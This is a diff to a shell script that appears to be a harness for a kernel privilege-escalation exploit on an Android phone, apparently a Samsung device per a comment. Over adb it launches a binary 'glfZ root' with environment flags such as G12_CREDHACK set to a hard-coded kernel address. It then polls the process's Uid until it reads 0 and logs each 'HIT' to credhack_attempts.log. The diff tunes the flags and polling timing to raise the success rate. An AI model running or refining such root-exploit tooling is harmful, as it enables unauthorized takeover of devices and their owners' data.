@@ -7,7 +7,7 @@ MINUP=${MINUP:-130}   # ★A611b: 三星经验——开机 <120s 时写窗口关
 BIN=tmp/root/bin/glf.p121; EXP=42ce65e9ea00f68fd3d91bd87f27f263
 LOG=tmp/root/credhack_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=500 G12_CREDHACK=0xffffff800a4e50d0 G12_LM_FAKE=1 G12_TREE_ROOT=1 G12_CRED_REAL=1 G12_MMAP_EV=1"
+E="$BASE G12_T2_DELAY=500 G12_LM_WAITER=1 G12_CREDHACK=0xffffff800a4e50d0 G12_CRED_REAL=1 G12_MMAP_EV=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
@@ -21,8 +21,8 @@ for A in $(seq 1 $MAX); do
   timeout 20 adb -s $DEV shell 'killall -9 glfZ 2>/dev/null; rm -f /data/local/tmp/gl_ev.bin /sdcard/gl_marks.txt' >/dev/null 2>&1
   timeout 25 adb -s $DEV shell "cd /data/local/tmp && $E nohup ./glfZ root >/dev/null 2>&1 &" >/dev/null 2>&1
   HIT=0
-  for k in $(seq 1 20); do
-    sleep 0.5
+  for k in $(seq 1 12); do
+    sleep 0.4
     P=$(timeout 6 adb -s $DEV shell 'pidof glfZ' 2>/dev/null|tr -d '\r'); [ -z "$P" ] && continue
     UU=$(timeout 6 adb -s $DEV shell "grep -E '^Uid' /proc/$P/status" 2>/dev/null|tr -d '\r')
     case "$UU" in *"0	0	0	0"*) echo "★★★ HIT $UU" | tee -a $LOG; HIT=1; break;; esac
